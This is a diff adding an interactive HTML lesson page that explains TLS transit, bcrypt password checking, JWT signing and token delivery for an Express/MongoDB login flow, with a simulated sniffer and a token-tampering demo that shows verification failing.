@@ -1,0 +1,1260 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Lesson 08-B | Auth Token Creation & The Network Journey</title>
+  <link rel="stylesheet" href="../../styles/common.css">
+  <script src="../../scripts/fullscreen.js"></script>
+  <script type="module">
+    import mermaid from 'https://cdn.jsdelivr.net/npm/mermaid@10/dist/mermaid.esm.min.mjs';
+    mermaid.initialize({ startOnLoad: true, theme: 'dark', securityLevel: 'loose' });
+  </script>
+  <style>
+    /* Custom Styling for Lesson 08-B Masterclass */
+    .lab-tab-bar {
+      display: flex;
+      gap: 0.5rem;
+      border-bottom: 1px solid var(--border-color);
+      padding-bottom: 0.75rem;
+      margin-bottom: 1.5rem;
+      overflow-x: auto;
+    }
+    .lab-tab-btn {
+      background: transparent;
+      border: 1px solid transparent;
+      color: var(--text-muted);
+      padding: 0.5rem 1rem;
+      border-radius: 8px;
+      font-size: 0.85rem;
+      font-weight: 600;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      gap: 0.5rem;
+      transition: all 0.2s ease;
+      white-space: nowrap;
+    }
+    .lab-tab-btn:hover {
+      background: rgba(255, 255, 255, 0.05);
+      color: #fff;
+    }
+    .lab-tab-btn.active {
+      background: rgba(99, 102, 241, 0.2);
+      border-color: rgba(99, 102, 241, 0.4);
+      color: #fff;
+      box-shadow: 0 0 15px rgba(99, 102, 241, 0.2);
+    }
+    .lab-content {
+      display: none;
+    }
+    .lab-content.active {
+      display: block;
+      animation: fadeIn 0.3s ease;
+    }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(6px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    /* Voyage Network Visualizer */
+    .network-track {
+      display: grid;
+      grid-template-columns: repeat(6, 1fr);
+      gap: 0.75rem;
+      position: relative;
+      margin: 1.5rem 0;
+      padding: 1rem 0;
+    }
+    @media (max-width: 900px) {
+      .network-track {
+        grid-template-columns: repeat(3, 1fr);
+        gap: 1rem;
+      }
+    }
+    .network-node {
+      background: #080d1a;
+      border: 1px solid var(--border-color);
+      border-radius: 10px;
+      padding: 1rem 0.75rem;
+      text-align: center;
+      position: relative;
+      transition: all 0.3s ease;
+      z-index: 2;
+    }
+    .network-node.active-packet {
+      border-color: var(--accent-cyan);
+      box-shadow: 0 0 20px rgba(6, 182, 212, 0.4);
+      transform: translateY(-4px);
+    }
+    .network-node.threat-node {
+      border-color: rgba(244, 63, 94, 0.4);
+      background: rgba(244, 63, 94, 0.05);
+    }
+    .node-icon {
+      font-size: 1.8rem;
+      margin-bottom: 0.4rem;
+    }
+    .node-title {
+      font-size: 0.8rem;
+      font-weight: 700;
+      color: #fff;
+      margin-bottom: 0.2rem;
+    }
+    .node-sub {
+      font-size: 0.68rem;
+      color: var(--text-faint);
+    }
+
+    /* Sniffer Radar Terminal */
+    .sniffer-terminal {
+      background: #03060d;
+      border: 1px solid var(--border-color);
+      border-radius: 8px;
+      padding: 1rem;
+      font-family: var(--font-mono);
+      font-size: 0.76rem;
+      line-height: 1.6;
+      color: #cbd5e1;
+      min-height: 150px;
+      position: relative;
+      overflow: hidden;
+    }
+    .sniffer-terminal::before {
+      content: "";
+      position: absolute;
+      top: 0; left: 0; right: 0; height: 2px;
+      background: linear-gradient(90deg, transparent, var(--accent-cyan), transparent);
+      animation: scanline 2.5s infinite linear;
+    }
+    @keyframes scanline {
+      0% { transform: translateY(0); opacity: 0.8; }
+      100% { transform: translateY(150px); opacity: 0; }
+    }
+
+    /* Stepper Timeline */
+    .stepper-nav {
+      display: flex;
+      gap: 0.4rem;
+      overflow-x: auto;
+      padding-bottom: 0.5rem;
+      margin-bottom: 1.25rem;
+    }
+    .step-pill {
+      background: #0b1120;
+      border: 1px solid var(--border-color);
+      color: var(--text-muted);
+      padding: 0.4rem 0.8rem;
+      border-radius: 20px;
+      font-size: 0.76rem;
+      font-weight: 600;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      gap: 0.4rem;
+      white-space: nowrap;
+      transition: all 0.2s;
+    }
+    .step-pill.active {
+      background: var(--accent-indigo);
+      border-color: var(--accent-indigo);
+      color: #fff;
+      box-shadow: 0 0 12px rgba(99, 102, 241, 0.4);
+    }
+    .step-card {
+      background: #070c17;
+      border: 1px solid var(--border-color);
+      border-radius: 12px;
+      padding: 1.5rem;
+      display: none;
+    }
+    .step-card.active {
+      display: block;
+      animation: fadeIn 0.3s ease;
+    }
+
+    /* JWT Tri-Color Box */
+    .jwt-color-box {
+      background: #040812;
+      border: 1px solid var(--border-color);
+      border-radius: 8px;
+      padding: 1rem;
+      font-family: var(--font-mono);
+      font-size: 0.8rem;
+      word-break: break-all;
+      line-height: 1.7;
+    }
+    .jwt-c-header { color: #f43f5e; font-weight: 600; }
+    .jwt-c-payload { color: #a855f7; font-weight: 600; }
+    .jwt-c-sig { color: #06b6d4; font-weight: 600; }
+
+    /* Comparison Split Cards */
+    .split-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 1.25rem;
+    }
+    @media (max-width: 768px) {
+      .split-grid { grid-template-columns: 1fr; }
+    }
+    .split-card {
+      background: #060a14;
+      border: 1px solid var(--border-color);
+      border-radius: 10px;
+      padding: 1.25rem;
+    }
+
+    /* Quiz Card */
+    .quiz-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 1rem;
+      margin-top: 1rem;
+    }
+    @media (max-width: 768px) {
+      .quiz-grid { grid-template-columns: 1fr; }
+    }
+    .quiz-item {
+      background: #070b16;
+      border: 1px solid var(--border-color);
+      border-radius: 8px;
+      padding: 1rem;
+    }
+    .quiz-btn {
+      display: block;
+      width: 100%;
+      text-align: left;
+      background: #0b1120;
+      border: 1px solid var(--border-color);
+      color: #cbd5e1;
+      padding: 0.5rem 0.8rem;
+      border-radius: 6px;
+      font-size: 0.78rem;
+      margin-top: 0.4rem;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+    .quiz-btn:hover {
+      background: #141f36;
+      color: #fff;
+    }
+    .quiz-btn.correct {
+      background: rgba(16, 185, 129, 0.2);
+      border-color: #10b981;
+      color: #10b981;
+      font-weight: 700;
+    }
+    .quiz-btn.wrong {
+      background: rgba(244, 63, 94, 0.2);
+      border-color: #f43f5e;
+      color: #f43f5e;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Top Navigation Bar -->
+  <header class="header-bar">
+    <a href="../../index.html" class="logo-badge">
+      <div class="logo-icon" style="background: linear-gradient(135deg, #06b6d4, #8b5cf6);">08-B</div>
+      <span>Auth Token Architecture & Network Journey</span>
+    </a>
+    <div style="display: flex; gap: 0.75rem;">
+      <a href="../lesson-08/visualizer.html" class="btn btn-secondary" style="padding: 0.35rem 0.8rem; font-size: 0.82rem;">← Lesson 08 (JWT Basics)</a>
+      <a href="../../index.html" class="btn btn-secondary" style="padding: 0.35rem 0.8rem; font-size: 0.82rem;">Portal</a>
+      <a href="../lesson-09/visualizer.html" class="btn btn-primary" style="padding: 0.35rem 0.8rem; font-size: 0.82rem;">Lesson 09 →</a>
+    </div>
+  </header>
+
+  <div class="deck-container">
+
+    <!-- Header Section -->
+    <div style="margin-bottom: 2rem; text-align: center;">
+      <span class="card-tag tag-backend">Module 2 &bull; Dedicated Masterclass</span>
+      <h1 style="font-size: 2.4rem; margin-top: 0.5rem; letter-spacing: -0.02em;">
+        The Auth Token Odyssey: Client to Server & Back
+      </h1>
+      <p style="color: var(--text-muted); max-width: 780px; margin: 0.5rem auto; font-size: 0.95rem;">
+        An interactive architectural simulator tracing how email & password travel safely through undersea cables via TLS 1.3, how Bcrypt and MongoDB verify credentials, how the JWT token is minted, and why the database does not save it.
+      </p>
+    </div>
+
+    <!-- Main Interactive Navigation Tabs -->
+    <div class="lab-tab-bar">
+      <button class="lab-tab-btn active" onclick="switchLabTab('voyage')">
+        🌐 1. The Great Packet Voyage (TLS vs HTTP)
+      </button>
+      <button class="lab-tab-btn" onclick="switchLabTab('stepper')">
+        🪜 2. The 7-Step Lifecycle Walkthrough
+      </button>
+      <button class="lab-tab-btn" onclick="switchLabTab('crypto')">
+        🔐 3. Cryptography & Token Sandbox
+      </button>
+      <button class="lab-tab-btn" onclick="switchLabTab('delivery')">
+        📦 4. Conveyance: Bearer vs HttpOnly Cookies
+      </button>
+      <button class="lab-tab-btn" onclick="switchLabTab('architecture')">
+        🏛️ 5. Diagrams & AI Prompts
+      </button>
+    </div>
+
+    <!-- ========================================================================= -->
+    <!-- TAB 1: THE GREAT PACKET VOYAGE (TLS VS HTTP INTERACTIVE SIMULATOR)        -->
+    <!-- ========================================================================= -->
+    <div id="tab-voyage" class="lab-content active">
+      <div class="section-block">
+        <div style="display: flex; justify-content: space-between; align-items: center; flex-wrap: wrap; gap: 1rem; margin-bottom: 1rem;">
+          <div>
+            <h2 style="font-size: 1.4rem;">🛰️ The In-Transit Mystery: Physical Journey & Wireshark Radar</h2>
+            <p style="color: var(--text-muted); font-size: 0.85rem;">
+              Watch credentials travel across Wi-Fi, ISPs, and undersea fiber cables. Toggle between HTTP and HTTPS to observe what packet sniffers see!
+            </p>
+          </div>
+          
+          <div style="display: flex; gap: 0.5rem; align-items: center;">
+            <label style="font-size: 0.78rem; font-weight: 700; color: var(--text-faint);">PROTOCOL:</label>
+            <button id="btnProtoHttps" class="btn btn-primary" onclick="setProtocol('https')" style="padding: 0.35rem 0.8rem; font-size: 0.78rem;">
+              🔒 HTTPS (TLS 1.3 Active)
+            </button>
+            <button id="btnProtoHttp" class="btn btn-secondary" onclick="setProtocol('http')" style="padding: 0.35rem 0.8rem; font-size: 0.78rem; color: #f43f5e;">
+              ⚠️ HTTP (Plaintext Insecure)
+            </button>
+          </div>
+        </div>
+
+        <div class="sim-container">
+          
+          <!-- Control Row -->
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem; flex-wrap: wrap; gap: 0.8rem;">
+            <div style="display: flex; gap: 0.6rem; align-items: center;">
+              <button class="btn btn-primary" id="btnLaunchPacket" onclick="launchPacketVoyage()">
+                🚀 Launch Request: POST /api/auth/login
+              </button>
+              <button class="btn btn-secondary" onclick="resetPacketVoyage()">
+                ⏹ Reset
+              </button>
+            </div>
+            
+            <div style="font-family: var(--font-mono); font-size: 0.75rem; color: var(--accent-cyan);" id="voyageStatus">
+              STATUS: Ready to transmit credentials payload
+            </div>
+          </div>
+
+          <!-- Network Physical Route Map -->
+          <div class="network-track">
+            
+            <div class="network-node" id="node-0">
+              <div class="node-icon">💻</div>
+              <div class="node-title">1. Client Browser</div>
+              <div class="node-sub">React Form & Memory</div>
+            </div>
+
+            <div class="network-node threat-node" id="node-1">
+              <div class="node-icon">📡</div>
+              <div class="node-title">2. Coffee Shop Wi-Fi</div>
+              <div class="node-sub">Airwaves & Packet Sniffers</div>
+            </div>
+
+            <div class="network-node threat-node" id="node-2">
+              <div class="node-icon">🏢</div>
+              <div class="node-title">3. Local ISP Node</div>
+              <div class="node-sub">Comcast / Jio / Vodafone</div>
+            </div>
+
+            <div class="network-node threat-node" id="node-3">
+              <div class="node-icon">🌊</div>
+              <div class="node-title">4. Submarine Cables</div>
+              <div class="node-sub">Transoceanic Fiber & IXPs</div>
+            </div>
+
+            <div class="network-node" id="node-4">
+              <div class="node-icon">☁️</div>
+              <div class="node-title">5. Cloud Reverse Proxy</div>
+              <div class="node-sub">TLS Termination (AWS/Nginx)</div>
+            </div>
+
+            <div class="network-node" id="node-5">
+              <div class="node-icon">⚙️</div>
+              <div class="node-title">6. Node.js Express</div>
+              <div class="node-sub">express.json() & Auth Handler</div>
+            </div>
+
+          </div>
+
+          <!-- Real-Time Packet Sniffer Radar -->
+          <div style="margin-top: 1.25rem;">
+            <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.4rem;">
+              <span style="font-size: 0.72rem; font-weight: 700; color: var(--text-faint); letter-spacing: 0.05em;">
+                WIRESHARK PACKET SNIFFER RADAR (INTERCEPTOR CONSOLE AT CURRENT NODE):
+              </span>
+              <span id="threatLevelBadge" class="card-tag tag-foundation" style="font-size: 0.68rem; padding: 0.15rem 0.5rem;">
+                TLS 1.3 SHIELD ACTIVE
+              </span>
+            </div>
+
+            <div class="sniffer-terminal" id="snifferOutput">
+              [WIRESHARK INTERCEPTOR RADAR READY]<br>
+              Awaiting TCP handshake and packet dispatch from Client Browser (Node 1)...<br>
+              Click "Launch Request" to send { email: "alice@example.com", password: "MySuperSecretPassword!2026" }.
+            </div>
+          </div>
+
+          <!-- Deep Dive Explanation Accordion -->
+          <div style="margin-top: 1.25rem; background: #060a14; border: 1px solid var(--border-color); border-radius: 8px; padding: 1rem; font-size: 0.82rem; color: #cbd5e1;">
+            <strong style="color: #fff;">💡 Why This Matters for Beginners:</strong>
+            <p style="margin-top: 0.4rem; line-height: 1.6;">
+              When students type a password into a form, they naturally worry: <em>"Can the internet cafe owner see my password? Can my internet provider read it?"</em><br>
+              Under <strong>HTTPS (TLS 1.3)</strong>, your computer negotiates an asymmetric cryptographic key with the destination server <em>before</em> sending data. All application packets are scrambled into AES-256 ciphertext. Even if an attacker records 100% of the fiber-optic traffic across an ocean, they only see mathematical gibberish!
+            </p>
+          </div>
+
+        </div>
+      </div>
+    </div>
+
+    <!-- ========================================================================= -->
+    <!-- TAB 2: THE 7-STEP LIFECYCLE WALKTHROUGH                                   -->
+    <!-- ========================================================================= -->
+    <div id="tab-stepper" class="lab-content">
+      <div class="section-block">
+        <h2 style="font-size: 1.4rem; margin-bottom: 0.5rem;">🪜 The 7-Stage End-to-End Authentication Journey</h2>
+        <p style="color: var(--text-muted); font-size: 0.85rem; margin-bottom: 1rem;">
+          Step through every precise milestone from client form dispatch to cryptographic signing and token storage.
+        </p>
+
+        <!-- Stepper Navigation Pills -->
+        <div class="stepper-nav" id="stepperPills">
+          <button class="step-pill active" onclick="goToStep(1)">1. Client Form</button>
+          <button class="step-pill" onclick="goToStep(2)">2. TLS Tunnel</button>
+          <button class="step-pill" onclick="goToStep(3)">3. MongoDB Query</button>
+          <button class="step-pill" onclick="goToStep(4)">4. Bcrypt Compare</button>
+          <button class="step-pill" onclick="goToStep(5)">5. Minting JWT</button>
+          <button class="step-pill" onclick="goToStep(6)">6. Does MongoDB Save It?</button>
+          <button class="step-pill" onclick="goToStep(7)">7. Conveyance Back</button>
+        </div>
+
+        <!-- Step Content Cards -->
+        
+        <!-- STEP 1 -->
+        <div class="step-card active" id="step-card-1">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+            <h3 style="color: var(--accent-cyan); font-size: 1.15rem;">Stage 1: Client Form & Payload Preparation</h3>
+            <span class="card-tag tag-frontend">Client (React)</span>
+          </div>
+          <p style="color: #cbd5e1; font-size: 0.88rem; line-height: 1.6; margin-bottom: 1rem;">
+            The user types <code>alice@example.com</code> and <code>MySuperSecretPassword!2026</code> into the React UI. Controlled components store the text in component state. When the submit button is clicked, <code>fetch()</code> or <code>axios</code> serializes the JavaScript object into a JSON string stream.
+          </p>
+          <div style="background: #03060f; border: 1px solid var(--border-color); border-radius: 6px; padding: 1rem; font-family: var(--font-mono); font-size: 0.78rem;">
+            <span style="color: #f43f5e;">POST</span> <span style="color: #fff;">/api/auth/login</span> HTTP/1.1<br>
+            <span style="color: #8b5cf6;">Host:</span> api.myapp.com<br>
+            <span style="color: #8b5cf6;">Content-Type:</span> application/json<br><br>
+            <span style="color: #10b981;">{ "email": "alice@example.com", "password": "MySuperSecretPassword!2026" }</span>
+          </div>
+        </div>
+
+        <!-- STEP 2 -->
+        <div class="step-card" id="step-card-2">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+            <h3 style="color: var(--accent-emerald); font-size: 1.15rem;">Stage 2: The In-Transit TLS 1.3 Tunnel</h3>
+            <span class="card-tag tag-foundation">The Internet (Physical Transit)</span>
+          </div>
+          <p style="color: #cbd5e1; font-size: 0.88rem; line-height: 1.6; margin-bottom: 1rem;">
+            The raw JSON payload is <strong>never</strong> transmitted in cleartext over the wire. The browser uses the server's SSL certificate and Diffie-Hellman key exchange to derive a unique 256-bit symmetric session key. The entire HTTP request (Headers + URL + Password Body) is encrypted with <strong>AES-256-GCM</strong>.
+          </p>
+          <div style="background: #03060f; border: 1px solid var(--border-color); border-radius: 6px; padding: 1rem; font-family: var(--font-mono); font-size: 0.78rem; color: #10b981;">
+            // What passes through the local Wi-Fi router and undersea cables:<br>
+            [TLSv1.3 Encrypted Application Record]<br>
+            Ciphertext: 0x9f82bc0144d21e883a00cc9b24fa10b981... [Indecipherable]
+          </div>
+        </div>
+
+        <!-- STEP 3 -->
+        <div class="step-card" id="step-card-3">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+            <h3 style="color: var(--accent-indigo); font-size: 1.15rem;">Stage 3: Server Ingestion & MongoDB Email Lookup</h3>
+            <span class="card-tag tag-backend">Express & MongoDB</span>
+          </div>
+          <p style="color: #cbd5e1; font-size: 0.88rem; line-height: 1.6; margin-bottom: 1rem;">
+            At the cloud edge, TLS is decrypted. Express's <code>express.json()</code> parses the payload into <code>req.body</code>. The backend queries MongoDB <strong>by email only</strong>: <code>const user = await User.findOne({ email });</code>. Notice: The server does NOT search for the password in MongoDB!
+          </p>
+          <div style="background: #03060f; border: 1px solid var(--border-color); border-radius: 6px; padding: 1rem; font-family: var(--font-mono); font-size: 0.78rem;">
+            <span style="color: #64748b;">// MongoDB Document Returned from Database:</span><br>
+            {<br>
+            &nbsp;&nbsp;<span style="color: #8b5cf6;">"_id":</span> "660fa48b12e4",<br>
+            &nbsp;&nbsp;<span style="color: #8b5cf6;">"email":</span> "alice@example.com",<br>
+            &nbsp;&nbsp;<span style="color: #8b5cf6;">"password":</span> <span style="color: #f43f5e;">"$2b$10$EixZaYVK1fsbw1ZfbX3OXePaWxn96p36WQOEG6Lruj3vjPGga31lW"</span>,<br>
+            &nbsp;&nbsp;<span style="color: #8b5cf6;">"role":</span> "admin"<br>
+            }
+          </div>
+        </div>
+
+        <!-- STEP 4 -->
+        <div class="step-card" id="step-card-4">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+            <h3 style="color: var(--accent-amber); font-size: 1.15rem;">Stage 4: The Bcrypt One-Way Mathematical Trapdoor</h3>
+            <span class="card-tag tag-backend">Bcrypt Engine</span>
+          </div>
+          <p style="color: #cbd5e1; font-size: 0.88rem; line-height: 1.6; margin-bottom: 1rem;">
+            Because Bcrypt is a <strong>one-way trapdoor function</strong>, the server cannot "decrypt" the stored hash back into a password. Instead, <code>bcrypt.compare(candidatePassword, user.password)</code> extracts the salt embedded in the stored hash, hashes Alice's candidate password with that same salt, and compares the two hashes in constant time.
+          </p>
+          <div style="background: #03060f; border: 1px solid var(--border-color); border-radius: 6px; padding: 1rem; font-family: var(--font-mono); font-size: 0.78rem;">
+            const isMatch = await bcrypt.compare(req.body.password, user.password);<br>
+            <span style="color: #10b981;">// Result: true ➔ Password verified!</span>
+          </div>
+        </div>
+
+        <!-- STEP 5 -->
+        <div class="step-card" id="step-card-5">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+            <h3 style="color: #8b5cf6; font-size: 1.15rem;">Stage 5: Minting the JWT (Cryptographic Signing)</h3>
+            <span class="card-tag tag-backend">JWT Minting Engine</span>
+          </div>
+          <p style="color: #cbd5e1; font-size: 0.88rem; line-height: 1.6; margin-bottom: 1rem;">
+            Because HTTP is stateless, the server creates a digital wristband. It bundles user identity claims (<code>id</code>, <code>role</code>), Base64Url encodes them, and signs them with <code>process.env.JWT_SECRET</code> using HMAC-SHA256. 
+            <strong style="color: #f43f5e;">Remember:</strong> The payload is encoded, NOT encrypted! Never put passwords in the payload.
+          </p>
+          <div class="jwt-color-box">
+            <span class="jwt-c-header">eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9</span>.<span class="jwt-c-payload">eyJpZCI6IjY2MGZhNDhiMTJlNCIsInJvbGUiOiJhZG1pbiIsImV4cCI6MTY5MDAzNjAwfQ</span>.<span class="jwt-c-sig">s8F9v0Lm_8KjW9x4Y1nPq7Zv2Rt6Ya...</span>
+          </div>
+        </div>
+
+        <!-- STEP 6 -->
+        <div class="step-card" id="step-card-6">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+            <h3 style="color: #06b6d4; font-size: 1.15rem;">Stage 6: The Big Question: Does MongoDB Save The Token?</h3>
+            <span class="card-tag tag-backend">Database Architecture</span>
+          </div>
+          <div style="background: rgba(6, 182, 212, 0.1); border: 1px solid rgba(6, 182, 212, 0.3); border-radius: 8px; padding: 1rem; margin-bottom: 1rem;">
+            <h4 style="color: #38bdf8; margin-bottom: 0.4rem;">🎯 Plain-English Truth: NO, MongoDB does NOT store the access token!</h4>
+            <p style="font-size: 0.85rem; color: #cbd5e1; line-height: 1.6;">
+              That is the entire architectural superpower of JWTs! The token is <strong>stateless</strong> and self-verifying. When Alice returns 10 minutes later with this token, the server verifies the cryptographic signature in CPU memory without touching the database!
+            </p>
+          </div>
+          <p style="color: #94a3b8; font-size: 0.82rem; line-height: 1.5;">
+            *Exception: If you use the <strong>Refresh Token pattern</strong>, the server stores a hashed <em>refresh token</em> in MongoDB for revocation purposes, while keeping the short-lived <em>access token</em> completely stateless.
+          </p>
+        </div>
+
+        <!-- STEP 7 -->
+        <div class="step-card" id="step-card-7">
+          <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 1rem;">
+            <h3 style="color: #10b981; font-size: 1.15rem;">Stage 7: Conveyance & Storage Back to the Client</h3>
+            <span class="card-tag tag-fullstack">Full-Stack Handshake</span>
+          </div>
+          <p style="color: #cbd5e1; font-size: 0.88rem; line-height: 1.6; margin-bottom: 1rem;">
+            The server sends an HTTP 200 OK response with the token and a sanitized user object (<code>_id</code>, <code>name</code>, <code>email</code>, <code>role</code> — password omitted!).
+            The token is conveyed either via <strong>JSON Response Body</strong> (stored in <code>localStorage</code>, sent in <code>Authorization: Bearer &lt;token&gt;</code>) or via <strong>HttpOnly Secure Cookie</strong> (immune to XSS attacks).
+          </p>
+          <div style="background: #03060f; border: 1px solid var(--border-color); border-radius: 6px; padding: 1rem; font-family: var(--font-mono); font-size: 0.78rem;">
+            <span style="color: #10b981;">HTTP/1.1 200 OK</span><br>
+            <span style="color: #8b5cf6;">Set-Cookie:</span> token=eyJhbG...; HttpOnly; Secure; SameSite=Strict<br>
+            <span style="color: #8b5cf6;">Content-Type:</span> application/json<br><br>
+            { "success": true, "user": { "_id": "660fa48b", "name": "Alice", "role": "admin" } }
+          </div>
+        </div>
+
+        <!-- Stepper Controls -->
+        <div style="display: flex; justify-content: space-between; align-items: center; margin-top: 1.5rem;">
+          <button class="btn btn-secondary" id="btnPrevStep" onclick="stepNav(-1)">
+            ◀ Previous Step
+          </button>
+          <span style="font-size: 0.8rem; color: var(--text-faint);" id="stepCounterLabel">
+            Step 1 of 7
+          </span>
+          <button class="btn btn-primary" id="btnNextStep" onclick="stepNav(1)">
+            Next Step ▶
+          </button>
+        </div>
+
+      </div>
+    </div>
+
+    <!-- ========================================================================= -->
+    <!-- TAB 3: CRYPTOGRAPHY & TOKEN SANDBOX (BCRYPT, JWT & DB IMPACT)             -->
+    <!-- ========================================================================= -->
+    <div id="tab-crypto" class="lab-content">
+      
+      <!-- Sub-Tool 1: Live Bcrypt Hasher & Verifier -->
+      <div class="section-block" style="margin-bottom: 2rem;">
+        <h2 style="font-size: 1.3rem; margin-bottom: 0.4rem;">🧪 1. Bcrypt One-Way Hashing Machine</h2>
+        <p style="color: var(--text-muted); font-size: 0.85rem; margin-bottom: 1.25rem;">
+          Test how a plaintext password turns into an irreversible hash with salt, and how <code>bcrypt.compare()</code> verifies candidate passwords without decrypting:
+        </p>
+
+        <div style="background: #070b16; border: 1px solid var(--border-color); border-radius: 8px; padding: 1.25rem;">
+          
+          <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 1.25rem; margin-bottom: 1rem;">
+            <div>
+              <label style="font-size: 0.75rem; color: var(--accent-amber); font-weight: 700; display: block; margin-bottom: 0.4rem;">
+                A. USER CREATION (STORED IN MONGODB):
+              </label>
+              <input type="text" id="cryptoPlainInput" value="MySuperSecretPassword!2026" oninput="updateBcryptSim()" style="width: 100%; background: #03060f; color: #fff; border: 1px solid var(--border-color); padding: 0.5rem 0.8rem; border-radius: 6px; font-family: var(--font-mono); font-size: 0.82rem;">
+              <div style="font-size: 0.7rem; color: var(--text-faint); margin-top: 0.3rem;">
+                Type any password to see the resulting Bcrypt hash format.
+              </div>
+            </div>
+
+            <div>
+              <label style="font-size: 0.75rem; color: var(--accent-cyan); font-weight: 700; display: block; margin-bottom: 0.4rem;">
+                B. LOGIN ATTEMPT (CANDIDATE PASSWORD IN req.body):
+              </label>
+              <input type="text" id="cryptoCandidateInput" value="MySuperSecretPassword!2026" oninput="updateBcryptSim()" style="width: 100%; background: #03060f; color: #fff; border: 1px solid var(--border-color); padding: 0.5rem 0.8rem; border-radius: 6px; font-family: var(--font-mono); font-size: 0.82rem;">
+              <div style="font-size: 0.7rem; color: var(--text-faint); margin-top: 0.3rem;">
+                Try changing a single letter to test bcrypt.compare() failure!
+              </div>
+            </div>
+          </div>
+
+          <!-- Stored Hash Anatomy Breakdown -->
+          <div style="background: #020409; border: 1px solid var(--border-color); border-radius: 6px; padding: 0.8rem; margin-bottom: 1rem; font-family: var(--font-mono); font-size: 0.78rem;">
+            <div style="color: var(--text-faint); font-size: 0.7rem; margin-bottom: 0.4rem;">STORED MONGODB HASH ANATOMY:</div>
+            <div id="bcryptHashDisplay">
+              <span style="color: #f43f5e;" title="Algorithm identifier: Bcrypt">$2b$</span><span style="color: #f59e0b;" title="Cost factor: 2^10 = 1024 hashing rounds">10$</span><span style="color: #8b5cf6;" title="Unique random 22-char salt">EixZaYVK1fsbw1ZfbX3OXe</span><span style="color: #10b981;" title="One-way scrambled password">PaWxn96p36WQOEG6Lruj3vjPGga31lW</span>
+            </div>
+          </div>
+
+          <!-- Live bcrypt.compare result -->
+          <div id="bcryptResultBadge" style="background: rgba(16, 185, 129, 0.15); border: 1px solid #10b981; border-radius: 6px; padding: 0.6rem 1rem; display: flex; align-items: center; justify-content: space-between;">
+            <span style="color: #10b981; font-weight: 700; font-size: 0.85rem;" id="bcryptResultText">
+              ✅ bcrypt.compare(candidate, stored) ➔ MATCH (200 OK)
+            </span>
+            <span style="font-family: var(--font-mono); font-size: 0.72rem; color: #cbd5e1;">Salt extracted & matched</span>
+          </div>
+
+        </div>
+      </div>
+
+      <!-- Sub-Tool 2: Live JWT Token Minter & Tamper Lab -->
+      <div class="section-block" style="margin-bottom: 2rem;">
+        <h2 style="font-size: 1.3rem; margin-bottom: 0.4rem;">🎟️ 2. Live JWT Minter & Tamper Detector</h2>
+        <p style="color: var(--text-muted); font-size: 0.85rem; margin-bottom: 1.25rem;">
+          A JWT consists of 3 parts: Header (Red), Payload (Purple), and Signature (Cyan). Try forging the user's role to see the signature verification fail!
+        </p>
+
+        <div style="background: #070b16; border: 1px solid var(--border-color); border-radius: 8px; padding: 1.25rem;">
+          
+          <div style="display: flex; gap: 0.5rem; margin-bottom: 1rem; flex-wrap: wrap;">
+            <button class="btn btn-secondary" onclick="tamperRole('admin')" style="color: #f43f5e; font-size: 0.78rem;">
+              ⚠️ Hacker Attack: Forge Payload ("role": "admin")
+            </button>
+            <button class="btn btn-secondary" onclick="tamperSecret()" style="color: #f59e0b; font-size: 0.78rem;">
+              🔑 Change Server Secret
+            </button>
+            <button class="btn btn-primary" onclick="resetJwtSim()" style="font-size: 0.78rem;">
+              🔄 Reset to Authentic Token
+            </button>
+          </div>
+
+          <div style="display: grid; grid-template-columns: 1.2fr 1fr; gap: 1.25rem;">
+            
+            <!-- Encoded & Decoded Box -->
+            <div>
+              <div style="font-size: 0.72rem; color: var(--text-faint); font-weight: 700; margin-bottom: 0.4rem;">
+                LIVE ENCODED JWT STRING (HEADER . PAYLOAD . SIGNATURE):
+              </div>
+              <div id="liveJwtString" class="jwt-color-box" style="margin-bottom: 1rem; min-height: 80px;">
+                <!-- Dynamically injected -->
+              </div>
+
+              <div style="display: flex; flex-direction: column; gap: 0.5rem;">
+                <div style="background: #020409; border-left: 3px solid #f43f5e; padding: 0.5rem 0.8rem; font-family: var(--font-mono); font-size: 0.75rem;">
+                  <strong style="color: #f43f5e;">HEADER:</strong> <span id="jwtHeaderJson">{ "alg": "HS256", "typ": "JWT" }</span>
+                </div>
+                <div style="background: #020409; border-left: 3px solid #a855f7; padding: 0.5rem 0.8rem; font-family: var(--font-mono); font-size: 0.75rem;">
+                  <strong style="color: #a855f7;">PAYLOAD:</strong> <span id="jwtPayloadJson">{ "id": "660fa48b", "role": "student" }</span>
+                </div>
+                <div style="background: #020409; border-left: 3px solid #06b6d4; padding: 0.5rem 0.8rem; font-family: var(--font-mono); font-size: 0.75rem;">
+                  <strong style="color: #06b6d4;">SECRET KEY:</strong> <span id="jwtSecretDisplay">process.env.JWT_SECRET = "super_secret_key_99"</span>
+                </div>
+              </div>
+            </div>
+
+            <!-- Verification Console -->
+            <div style="background: #03060f; border: 1px solid var(--border-color); border-radius: 8px; padding: 1rem; display: flex; flex-direction: column;">
+              <div style="font-size: 0.72rem; color: var(--text-faint); font-weight: 700; margin-bottom: 0.5rem;">
+                EXPRESS BOUNCER: jwt.verify(token, process.env.JWT_SECRET)
+              </div>
+              <div id="jwtVerifyLog" style="flex: 1; font-family: var(--font-mono); font-size: 0.75rem; line-height: 1.6; color: #cbd5e1; min-height: 150px;">
+                // Token verification output will display here...
+              </div>
+            </div>
+
+          </div>
+
